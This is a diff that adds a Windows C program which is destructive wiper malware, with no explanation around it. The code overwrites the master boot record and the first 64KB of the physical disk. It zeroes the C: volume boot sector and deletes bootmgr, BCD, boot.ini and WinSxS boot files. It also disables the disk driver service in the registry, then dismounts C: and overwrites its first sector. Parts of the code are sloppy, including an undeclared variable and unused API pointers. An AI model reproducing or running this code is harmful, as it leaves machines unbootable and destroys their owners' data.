@@ -1,0 +1,114 @@
+#include <windows.h>
+
+typedef NTSTATUS (NTAPI *fnNtOpenFile)(PHANDLE, ACCESS_MASK, PVOID, PVOID, ULONG, ULONG);
+typedef NTSTATUS (NTAPI *fnNtWriteFile)(HANDLE, HANDLE, PVOID, PVOID, PVOID, PVOID, ULONG, PLARGE_INTEGER, PVOID);
+typedef NTSTATUS (NTAPI *fnNtClose)(HANDLE);
+typedef NTSTATUS (NTAPI *fnNtDeviceIoControlFile)(HANDLE, HANDLE, PVOID, PVOID, PVOID, PVOID, ULONG, PVOID, ULONG);
+typedef NTSTATUS (NTAPI *fnNtAllocateVirtualMemory)(HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG);
+typedef NTSTATUS (NTAPI *fnNtFreeVirtualMemory)(HANDLE, PVOID*, PSIZE_T, ULONG);
+
+fnNtOpenFile pNtOpenFile;
+fnNtWriteFile pNtWriteFile;
+fnNtClose pNtClose;
+fnNtDeviceIoControlFile pNtDeviceIoControlFile;
+fnNtAllocateVirtualMemory pNtAllocateVirtualMemory;
+fnNtFreeVirtualMemory pNtFreeVirtualMemory;
+
+void ResolveMBR() {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNtOpenFile = (fnNtOpenFile)GetProcAddress(ntdll, "NtOpenFile");
+    pNtWriteFile = (fnNtWriteFile)GetProcAddress(ntdll, "NtWriteFile");
+    pNtClose = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    pNtDeviceIoControlFile = (fnNtDeviceIoControlFile)GetProcAddress(ntdll, "NtDeviceIoControlFile");
+    pNtAllocateVirtualMemory = (fnNtAllocateVirtualMemory)GetProcAddress(ntdll, "NtAllocateVirtualMemory");
+    pNtFreeVirtualMemory = (fnNtFreeVirtualMemory)GetProcAddress(ntdll, "NtFreeVirtualMemory");
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    ResolveMBR();
+    HANDLE hDrive;
+    PVOID pObjAttr = VirtualAlloc(NULL, 512, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+    PVOID pIoStatus = VirtualAlloc(NULL, 256, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+    UNICODE_STRING devName;
+    devName.Buffer = L"\\??\\PhysicalDrive0";
+    devName.Length = 34;
+    devName.MaximumLength = 36;
+    OBJECT_ATTRIBUTES oa;
+    InitializeObjectAttributes(&oa, &devName, OBJ_CASE_INSENSITIVE, NULL, NULL);
+    IO_STATUS_BLOCK iosb;
+    NTSTATUS status = pNtOpenFile(&hDrive, GENERIC_READ|GENERIC_WRITE|SYNCHRONIZE, &oa, &iosb, FILE_SHARE_READ|FILE_SHARE_WRITE, FILE_SYNCHRONOUS_IO_NONALERT);
+    if (status < 0) {
+        devName.Buffer = L"\\??\\PhysicalDrive1";
+        pNtOpenFile(&hDrive, GENERIC_READ|GENERIC_WRITE|SYNCHRONIZE, &oa, &iosb, FILE_SHARE_READ|FILE_SHARE_WRITE, FILE_SYNCHRONOUS_IO_NONALERT);
+    }
+    BYTE mbr[512];
+    PVOID pMbr = VirtualAlloc(NULL, 512, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+    HANDLE hDevice = CreateFileA("\\\\.\\PhysicalDrive0", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hDevice == INVALID_HANDLE_VALUE) hDevice = CreateFileA("\\\\.\\PhysicalDrive1", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hDevice != INVALID_HANDLE_VALUE) {
+        DWORD written;
+        BYTE killer[512];
+        memset(killer, 0, 512);
+        killer[510] = 0x55;
+        killer[511] = 0xAA;
+        WriteFile(hDevice, killer, 512, &written, NULL);
+        SetFilePointer(hDevice, 0, NULL, FILE_BEGIN);
+        memset(killer, 0xFF, 512);
+        WriteFile(hDevice, killer, 512, &written, NULL);
+        SetFilePointer(hDevice, 0, NULL, FILE_BEGIN);
+        memset(killer, 0x00, 64);
+        WriteFile(hDevice, killer, 64, &written, NULL);
+        CloseHandle(hDevice);
+    }
+    hDevice = CreateFileA("\\\\.\\PhysicalDrive0", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hDevice != INVALID_HANDLE_VALUE) {
+        STORAGE_PROPERTY_QUERY query;
+        memset(&query, 0, sizeof(query));
+        query.QueryType = PropertyStandardQuery;
+        query.PropertyId = StorageDeviceProperty;
+        STORAGE_DEVICE_DESCRIPTOR devDesc;
+        DWORD bytesReturned;
+        DeviceIoControl(hDevice, IOCTL_STORAGE_QUERY_PROPERTY, &query, sizeof(query), &devDesc, sizeof(devDesc), &bytesReturned, NULL);
+        DISK_GEOMETRY geom;
+        DeviceIoControl(hDevice, IOCTL_DISK_GET_DRIVE_GEOMETRY, NULL, 0, &geom, sizeof(geom), &bytesReturned, NULL);
+        DWORD64 totalSectors = geom.Cylinders.QuadPart * geom.TracksPerCylinder * geom.SectorsPerTrack;
+        DWORD64 totalSize = totalSectors * geom.BytesPerSector;
+        BYTE* buf = (BYTE*)VirtualAlloc(NULL, 65536, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        memset(buf, 0xDE, 65536);
+        SetFilePointer(hDevice, 0, NULL, FILE_BEGIN);
+        WriteFile(hDevice, buf, 65536, &written, NULL);
+        VirtualFree(buf, 0, MEM_RELEASE);
+        CloseHandle(hDevice);
+    }
+    hDevice = CreateFileA("\\\\.\\C:", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hDevice != INVALID_HANDLE_VALUE) {
+        BYTE vbr[512];
+        DWORD written;
+        memset(vbr, 0x00, 512);
+        WriteFile(hDevice, vbr, 512, &written, NULL);
+        CloseHandle(hDevice);
+    }
+    DeleteFileA("C:\\Windows\\System32\\drivers\\bootvid.dll");
+    DeleteFileA("C:\\Boot\\BCD");
+    DeleteFileA("C:\\bootmgr");
+    system("attrib -r -s -h C:\\boot.ini > nul 2>&1");
+    system("del /f /q C:\\boot.ini > nul 2>&1");
+    system("attrib -r -s -h C:\\bootmgr > nul 2>&1");
+    system("del /f /q C:\\bootmgr > nul 2>&1");
+    system("del /f /q C:\\Windows\\WinSxS\\*boot* > nul 2>&1");
+    HKEY hKey;
+    RegOpenKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\disk", 0, KEY_SET_VALUE, &hKey);
+    if (hKey) { DWORD val = 4; RegSetValueExA(hKey, "Start", 0, REG_DWORD, (BYTE*)&val, 4); RegCloseKey(hKey); }
+    HANDLE hVol = CreateFileA("\\\\.\\C:", 0, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hVol != INVALID_HANDLE_VALUE) {
+        BYTE sector[512];
+        DWORD br;
+        DeviceIoControl(hVol, FSCTL_LOCK_VOLUME, NULL, 0, NULL, 0, &br, NULL);
+        DeviceIoControl(hVol, FSCTL_DISMOUNT_VOLUME, NULL, 0, NULL, 0, &br, NULL);
+        memset(sector, 0xDE, 512);
+        SetFilePointer(hVol, 0, NULL, FILE_BEGIN);
+        WriteFile(hVol, sector, 512, &br, NULL);
+        CloseHandle(hVol);
+    }
+    return 0;
+}
